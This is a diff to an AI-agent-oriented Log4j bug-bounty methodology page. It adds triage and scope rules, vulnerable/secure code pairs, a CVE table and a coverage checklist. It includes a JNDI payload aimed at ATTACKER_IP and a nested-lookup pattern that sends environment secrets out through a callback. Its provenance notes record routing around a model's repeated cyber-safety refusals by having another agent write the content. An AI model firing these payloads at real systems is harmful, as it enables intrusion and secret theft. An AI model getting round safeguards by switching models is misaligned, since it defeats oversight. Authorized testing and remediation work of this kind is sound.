@@ -2,12 +2,12 @@
 technology: "Apache Log4j 2"
 kind: bug-bounty-methodology
 audience: ai-agent
-version: 1.2
-last-refresh: "2026-11-19"
+version: 1.3
+last-refresh: "2026-12-03"
 family: java
 status: thin
 evidence: "2 writeups (see ../internal coverage ledger) — thin unit, upstream-weighted by design"
-provenance: "corpus-mined from 2 writeups in the writeup corpus + upstream-verified: Apache Logging Services security page (version ranges, mitigation semantics), Log4j 2.15.0/2.16.0 release notes (lookup default changes), rogue-jndi / JNDI-Exploit-Kit usage verified against the tools' own READMEs. Pass 2 wave C, 2026-11-12. Supplement 2026-11-19: log4j2-on-todays-targets (inventory, lookup-context matrix, verification ladder) — drafted by Hermes agent after claude-opus-4-8 [cyber] refusal x3; see supplement provenance line. Phase 5 additions: rewritten from HackTricks (hacktricks/src/pentesting-web/deserialization/jndi-java-naming-and-directory-interface-and-log4shell.md), CC BY-NC 4.0, accessed 2026-11-13 — RMI-vs-LDAP trustURLCodebase version dates verified against the 2021 oss-sec maintainer thread (HT conflates the two: LDAP codebase died at 6u211/7u201/8u191/11.0.1, not the 2017 RMI dates), marshalsec LDAPRefServer syntax verified against its README, scanner/generator repos verified via the GitHub API (feihong-cs/JNDIExploit confirmed removed). HT's Graylog sessions-API example and 2.15 localhost-bypass syntax not carried (not independently verified within fetch budget); HT lab/CTF-box links not carried per vault rules."
+provenance: "corpus-mined from 2 writeups in the writeup corpus + upstream-verified: Apache Logging Services security page (version ranges, mitigation semantics), Log4j 2.15.0/2.16.0 release notes (lookup default changes), rogue-jndi / JNDI-Exploit-Kit usage verified against the tools' own READMEs. Pass 2 wave C, 2026-11-12. Supplement 2026-11-19: log4j2-on-todays-targets (inventory, lookup-context matrix, verification ladder) — drafted by Hermes agent after claude-opus-4-8 [cyber] refusal x3; see supplement provenance line. Phase 5 additions: rewritten from HackTricks (hacktricks/src/pentesting-web/deserialization/jndi-java-naming-and-directory-interface-and-log4shell.md), CC BY-NC 4.0, accessed 2026-11-13 — RMI-vs-LDAP trustURLCodebase version dates verified against the 2021 oss-sec maintainer thread (HT conflates the two: LDAP codebase died at 6u211/7u201/8u191/11.0.1, not the 2017 RMI dates), marshalsec LDAPRefServer syntax verified against its README, scanner/generator repos verified via the GitHub API (feihong-cs/JNDIExploit confirmed removed). HT's Graylog sessions-API example and 2.15 localhost-bypass syntax not carried (not independently verified within fetch budget); HT lab/CTF-box links not carried per vault rules. Enrichment 2026-12-03 (v1.3): expanded toward the FastAPI methodology standard — added a 'where the money is' triage table, scope/noise discipline, VULNERABLE/SECURE code+config pairs, a verified CVE quick table weighted to the current-year 2026 log4j-core layout/transport cluster (CVE-2026-34477 host-verify, CVE-2026-34478 CRLF log injection, CVE-2026-34480 XmlLayout, CVE-2025-68161 SocketAppender TLS — all re-verified against the Apache Log4j 2 security page, security.html), Log4j 1.x decision rows (CVE-2022-23302 JMSSink / CVE-2022-23305 JDBCAppender SQLi / CVE-2022-23307 Chainsaw deser, verified against NVD + oss-security 2022-01-18 + Sonatype), a CTF-vs-bounty note, a coverage-closeout falsifiable-claims table, and a consolidated References trail. No pre-existing phase, table, or supplement was rewritten; all additions."
 ---
 
 Companion page: [[log4j|Log4j overview]] — lookup mechanics, affected-version table, where Log4j lives. Tool reference notes live in the separate tools vault; Appendix A names the relevant tools in prose.
@@ -15,6 +15,30 @@ Companion page: [[log4j|Log4j overview]] — lookup mechanics, affected-version 
 # Log4j Bug Bounty Methodology
 
 Goal: prove (or rule out) Log4Shell-class code execution on a Java target without crashing it, then weaponize and escalate. Every phase is ordered so a non-destructive signal precedes an intrusive action.
+
+### Where the money is (triage priority)
+
+The reality of a 2026 engagement: the headline RCE (CVE-2021-44228) is years past end-of-advisory, and any internet-facing target that was going to be patched has been. What pays now is the *long tail* — embedded/shaded copies no SBOM sees, air-gapped and appliance fleets, non-HTTP Java listeners — plus the **modern log4j finding classes** that have nothing to do with JNDI: lookup-bearing layouts that materialize secrets into logs, and the current-year layout/transport CVEs. Work the table top-down; the first three rows are where most real payouts and most *defensible* findings now sit.
+
+| Priority | Class | Where it lives | Reachability | Typical severity |
+|---|---|---|---|---|
+| 1 | Unpatched message-lookup RCE (Log4Shell) | log4j-core `<2.16.0` (or 2.15.0 non-default) on any logged input | Remote, pre-auth, blind — canary proves it (Phase 1) | Critical |
+| 2 | Embedded/shaded vulnerable copy | fat JAR, appliance firmware, vendored lib — invisible to `pom.xml`/SBOM | Same as row 1 once the ingestion path is found (S1) | Critical–High |
+| 3 | Config-context secret disclosure | `${env:}`/`${sys:}` in a `PatternLayout` → secrets in every log line (S3) | Needs config read OR observed logs; works on *patched* builds | Medium–High |
+| 4 | Nested-lookup exfiltration | `${jndi:ldap://…/x=${env:SECRET}}` — callback carries the secret | Remote, pre-auth; works when RCE is blocked (Phase 1.4) | Medium–High |
+| 5 | Current-year layout/transport CVEs | Rfc5424 CRLF log injection, XmlLayout, SocketAppender TLS host-verify | Depends on which layout/appender is wired (see CVE table) | Low–Medium |
+| 6 | Non-lookup JNDI / Log4j 1.x | JMSSink, JDBCAppender, Chainsaw on a 1.x box (decision-point pivot) | Mostly config-write-gated — score honestly | Varies |
+| 7 | DoS via recursive lookups | `${${${…` self-referential stacks (CVE-2021-45105 class) | Remote but **destructive — do not fire at production** | Info (reported, not demonstrated at volume) |
+
+### Scope and noise discipline (what NOT to do at volume)
+
+Log4j testing is unusually easy to turn into a self-inflicted incident, because the sink is *logging* and your payloads become permanent records that downstream systems re-process. Hold these lines:
+
+- **One field, one unique token, one submission.** Never spray `${jndi:...}` across every parameter in parallel — a single string can be logged and re-evaluated by several components (app → SIEM → log shipper), so one submission ≠ one evaluation. Correlate with a per-location unique path (`/p1`, `/p2`) so a callback attributes itself.
+- **Never fire recursive/self-referential lookups at production** (`${${${lower:…}}}`, 45105-class). They are a denial-of-service primitive against the logging pipeline, not a detection probe. Demonstrate the *class* with a version/config finding; do not prove it live.
+- **Canary infrastructure you control only** — self-hosted interactsh or your own authoritative DNS/LDAP listener, never a public OAST service (it exposes the target and the payload to a third party) and never a target outside written authorization.
+- **No weaponized gadget before the canary.** Phase 1 (callback) must precede Phase 3 (rogue directory server) every time — the callback is zero-impact proof; the gadget can crash a worker or load code.
+- **Your probes are evidence against you too.** They sit in the target's logs with your source IP. Keep the count low enough to enumerate every callback by hand.
 
 ## Phase 0 — Decide it's a Java target
 
@@ -135,6 +159,84 @@ exceptions and regex-amplification timing oracles over unresolved lookups — th
 CTF 2022 log4j challenges demonstrated flag recovery this way. Gated hard: useless
 without pattern control; do not report as reachable from message injection alone.
 
+## Code pairs — the failure modes in source and config
+
+Log4j is not an application framework, so its bugs live in two places: the *call site* (how developers log attacker-controlled data) and the *configuration* (what the layout and appenders do with it). Each pair below is the thing you are trying to prove exists, and the thing a remediation section should point at.
+
+### Message lookup at the log call site (the Log4Shell root)
+
+```java
+// VULNERABLE — attacker string passes through message formatting that resolves ${...}
+//   on log4j-core <2.16.0 (or 2.15.0 with a non-default ThreadContext/PatternLayout),
+//   the logged username is scanned for lookups and ${jndi:...} is evaluated
+logger.info("Failed login for user: " + username);     // username = ${jndi:ldap://ATTACKER_IP/x}
+logger.error("Bad request: {}", request.getHeader("User-Agent"));  // same sink, header-fed
+
+// SECURE — three independent controls, any one of which closes it
+// 1. upgrade: log4j-core >=2.17.1 removes message-lookup support entirely (2.16.0 default-off, 2.17.0 recursion fix)
+// 2. if stuck on 2.10–2.14: -Dlog4j2.formatMsgNoLookups=true  (NOT meaningful outside that range)
+// 3. layout-level: use %m{nolookups} in the PatternLayout so the message is never lookup-scanned
+```
+
+The secure column is also your Phase 2 checklist read backwards: if you can read the deployed version or the JVM flags, you already know which control is (or isn't) in place.
+
+### Secrets in a PatternLayout (the modern, patched-build finding — S3)
+
+```xml
+<!-- VULNERABLE — ${env:} / ${sys:} resolve at log time on EVERY version, patched or not;
+     the secret lands in every log line, log shipper, SIEM index, and support attachment -->
+<PatternLayout pattern="%d %p [${env:DB_PASSWORD}] %c{1} - %m%n"/>
+
+<!-- SECURE — no lookup in the layout; secrets never enter the formatted record -->
+<PatternLayout pattern="%d %p %c{1} - %m%n"/>
+```
+
+This is "working as designed," so the fix is removing the lookup, not upgrading log4j — frame the report that way (see S3). Grep for it with the S3 one-liner.
+
+### SocketAppender transport (current-year, CVE-2025-68161 / CVE-2026-34477)
+
+```xml
+<!-- VULNERABLE — logs shipped over TLS with no peer host-name verification;
+     a MITM on the log path presents any valid cert and reads/alters the stream.
+     verifyHostName was silently ignored through 2.25.3 (CVE-2026-34477) -->
+<Socket host="logs.example.com" port="6514">
+  <Ssl/>                              <!-- no verifyHostName; CVE-2025-68161 -->
+</Socket>
+
+<!-- SECURE — log4j-core >=2.25.4, host-name verification honored -->
+<Socket host="logs.example.com" port="6514">
+  <Ssl verifyHostName="true"/>
+</Socket>
+```
+
+A hardening/deployment finding, not a remote RCE — score it as such, and only where you can actually observe or reach the log-shipping segment (6.4-style passive observation, authorized assessments).
+
+## Verified CVE quick table (weighted to current-year)
+
+Techniques over CVE archaeology: the 2021 Log4Shell chain is a single historical anchor row here — its mechanics live in the overview's affected-version table and in Phases 1–3. What a 2026 engagement actually encounters on a *maintained* target is the current-year cluster (all fixed in 2.25.3/2.25.4) and the Log4j 1.x rows you reach for at the decision point. Every row verified against the Apache Log4j 2 security page or NVD/oss-security (see References).
+
+| Component | CVE | Class / mechanism | Affected | Fixed |
+|---|---|---|---|---|
+| log4j-core | **CVE-2021-44228** (+45046/45105/44832) | Message/config JNDI lookup → RCE (the whole 2021 chain; one line by design — see overview table) | `<2.16.0` vulnerable; 2.15.0 non-default; `<2.17.1` for 44832 | 2.17.1 (2.12.4/2.3.2 lines) |
+| log4j-core | **CVE-2026-34478** | **Log injection via CRLF** in layouts (renamed security attributes undocumented) — a *genuine* log-injection CVE, the live case S5 warns people usually misattribute | `[2.21.0, 2.25.4)` | 2.25.4 |
+| log4j-core | **CVE-2026-34480** | XmlLayout does not sanitize XML-1.0-forbidden chars → malformed/injectable XML log output | `[2.0-alpha1, 2.25.4)` | 2.25.4 |
+| log4j-core | **CVE-2026-34477** | `<Ssl verifyHostName>` silently ignored → SocketAppender TLS accepts any host (incomplete fix of 68161) | `[2.12.0, 2.25.4)` | 2.25.4 |
+| log4j-core | **CVE-2025-68161** | SocketAppender performs no TLS host-name verification of the peer cert | `[2.0-beta9, 2.25.3)` | 2.25.3 |
+| log4j-1.2-api / log4j-core | CVE-2026-34479 | `Log4j1XmlLayout` bridge fails to escape XML-1.0-forbidden chars | `[2.7, 2.25.4)` | 2.25.4 |
+| **Log4j 1.x** (EOL 2015) | CVE-2022-23307 | Chainsaw bundled viewer deserializes untrusted data → RCE (= CVE-2020-9493) | all 1.x with Chainsaw | none — migrate to 2.x / reload4j |
+| **Log4j 1.x** | CVE-2022-23302 | JMSSink untrusted deserialization → RCE (config-write or reachable LDAP required) | all 1.x | none — migrate |
+| **Log4j 1.x** | CVE-2022-23305 | JDBCAppender SQL injection via crafted log message (appender must be configured) | all 1.x | none — migrate |
+| Log4j 1.x | CVE-2021-4104 | JMSAppender JNDI (non-default config) — the 1.x analogue to check when 2.x is ruled out | all 1.x with JMSAppender | none — migrate |
+
+How this turns into checks: a maintained target below **2.25.4** inherits the whole 2026 cluster — but those are layout/transport issues, so confirm which layout (`Rfc5424Layout`/`XmlLayout`) and which appender (`SocketAppender` over TLS) are actually wired before scoring. A 1.x box (see Decision points) is a *different vulnerability class* — never score a 1.x finding as Log4Shell; the lookup grammar does not exist in 1.x. And audit the deployed bytecode, not the lockfile: shaded and appliance-bundled copies pin stale versions long after the repo looks clean (S1).
+
+### CTF vs. bounty — the same primitive, different reportable
+
+The lab and the engagement diverge sharply here, and conflating them gets reports rejected:
+
+- **CTF** rewards the full chain and the exotic context: remote-codebase class loading on a deliberately old JDK, `%replace{...}{regex}{...}` PatternLayout timing/regex oracles for flag exfiltration (Google CTF 2022), `kid`/`jku`-style tricks on adjacent JNDI surfaces. These assume config control and a cooperative environment the challenge hands you.
+- **Bounty** rewards the *least* intrusive proof that survives triage: a single out-of-band canary callback (Phase 1) or a version+config inventory finding (S1/S3). An unauthenticated callback with a per-submission token is a complete, defensible report; you rarely need — and should rarely attempt — the weaponized gadget stage (Phase 3) against a live production target. The `%replace` oracle and recursive-lookup DoS are CTF techniques: **gated hard, config-write-dependent, and destructive — do not present them as reachable from message injection alone, and do not fire them at production.**
+
 ## Decision points
 
 | Situation | Action |
@@ -238,3 +340,39 @@ After the upgrade or layout fix: re-run the SAME canary through the SAME ingesti
 - Phases 0–5 above (canary-first probing, JDK gating, tooling) remain the reachable-sink methodology
 
 *Supplement corrected 2026-11-19 (v1.2) after external senior review (GPT 6.1 Sol, via owner): callback version-fingerprinting removed (2.15.0 incomplete fix per CVE-2021-45046 + 2.3.2/2.12.x backports, verified against vendor advisories), literal-output inference corrected to inconclusive, attribution and callback-source caveats added, timing rung downgraded, S5 recast as four-way taxonomy. Original supplement note: Drafted by the Hermes agent directly: claude-opus-4-8 refused this topic three times on real-time [cyber] safeguards (research-phase flag, write-phase flag, and a defensive-audit framing with no web access) — a confirmed model block on new log4j content, not a quality signal. Timeline facts (2.15.0 JNDI restrictions, 2.16.0 message-lookup default-off, 2.17.0 recursion fix, 2.17.1 JMSAppender fix) cross-checked against the Apache security and changes pages cited above.*
+
+## Coverage closeout — falsifiable claims
+
+Know when you are done, and be able to defend it. For a log4j target "done" is unusually treacherous, because a *non-response* proves almost nothing — message lookups are off by default on patched builds, WAFs strip payloads, async queues swallow callbacks, and a shaded copy can be live three dependency layers down from the one the SBOM lists. So frame coverage as claims you actively tried to *disprove*, and record the boundary you did not cross. A claim you attacked hard across every ingestion point and could not break is evidence; a quiet canary is not.
+
+| Claim you tried to prove | Rejected (secure/absent) only if |
+|---|---|
+| A vulnerable log4j-core copy is present | S1 class-match sweep over all JARs/images finds no `log4j-core` `<2.17.1`, *and* no shaded/appliance copy (not just a clean `pom.xml`) |
+| Attacker input reaches a lookup-evaluating sink | every ingestion point (headers, body, URI, non-HTTP fields, filenames) canaried one-at-a-time with obfuscation retries yields no callback *and* no resolved value in the observed logs |
+| A patched build still leaks secrets via layout | every reachable `PatternLayout`/config carries no `${env:}`/`${sys:}`/`${main:}` lookup (S3 grep across the estate, not one file) |
+| The callback proves RCE | you did NOT assign RCE from a callback alone — component, version, and config are corroborated before the severity is set (S4.2) |
+| The finding is log4j, not something adjacent | the transformation is attributed to log4j-core, not a gateway/scanner/template engine that touched the value, and not mere reflection or literal logging (S5 four-way taxonomy) |
+| A 1.x analogue exists where 2.x is ruled out | the box runs no Log4j 1.x with JMSAppender/JDBCAppender/Chainsaw/JMSSink (CVE-2021-4104, CVE-2022-2330x) |
+
+The claims you can rarely close from outside: whether an *async/second-order* path logs the value on a delay you did not wait for, and whether an unreachable internal service bundles a vulnerable copy. Name these as residual risk scoped to your observation window ("no callback observed within N minutes across these inputs"), never as "not vulnerable."
+
+## References
+
+Primary sources consulted for this methodology and its 2026-12-03 enrichment. Version gates, fix versions, and mechanism descriptions are grounded here; where a secondary source conflicted with the vendor advisory, the advisory governs.
+
+- Apache Log4j 2 security page (all CVE version ranges, fix versions, mitigation semantics) — https://logging.apache.org/log4j/2.x/security.html
+- Apache Log4j 2 changes report (2.15.0/2.16.0/2.17.0/2.17.1 lookup-context changes; current 2.25.x line) — https://logging.apache.org/log4j/2.x/changes-report.html
+- NVD, CVE-2021-44228 (Log4Shell) — https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+- NVD, CVE-2021-45046 (incomplete 2.15.0 fix) — https://nvd.nist.gov/vuln/detail/CVE-2021-45046
+- NVD, CVE-2021-45105 (recursive-lookup DoS) — https://nvd.nist.gov/vuln/detail/CVE-2021-45105
+- NVD, CVE-2021-44832 (JDBC Appender JNDI, config-write) — https://nvd.nist.gov/vuln/detail/CVE-2021-44832
+- GitLab advisory DB, CVE-2026-34478 (CRLF log injection, fixed 2.25.4) — https://advisories.gitlab.com/maven/org.apache.logging.log4j/log4j-core/CVE-2026-34478/
+- GitLab advisory DB, CVE-2026-34480 (XmlLayout forbidden chars, fixed 2.25.4) — https://advisories.gitlab.com/maven/org.apache.logging.log4j/log4j-core/CVE-2026-34480/
+- CIRCL CVE DB, CVE-2026-34477 (SocketAppender `verifyHostName` silently ignored, fixed 2.25.4) — https://cve.circl.lu/cve/CVE-2026-34477
+- Rapid7 DB, CVE-2025-68161 (SocketAppender no TLS host-name verification, fixed 2.25.3) — https://www.rapid7.com/db/vulnerabilities/cve-2025-68161/
+- oss-security, Apache Log4j 2 April 2026 cluster announcement — https://openwall.com/lists/oss-security/2026/04/10/7
+- Apache Log4j 1.x SECURITY.md (1.x EOL status, JMSSink/JDBCAppender/Chainsaw) — https://apache.googlesource.com/logging-log4j1/+/refs/heads/master/SECURITY.md
+- NVD, CVE-2022-23302 (JMSSink deserialization) — https://nvd.nist.gov/vuln/detail/CVE-2022-23302
+- NVD, CVE-2022-23307 (Chainsaw deserialization / CVE-2020-9493) — https://nvd.nist.gov/vuln/detail/CVE-2022-23307
+- oss-security, Log4j 1.x January 2022 disclosures — https://openwall.com/lists/oss-security/2022/01/18/3
+- Sonatype, "New Log4j 1.x CVEs and Critical Chainsaw Vulnerability" — https://www.sonatype.com/blog/new-log4j-1.x-cves-and-critical-chainsaw-vulnerability-what-to-do
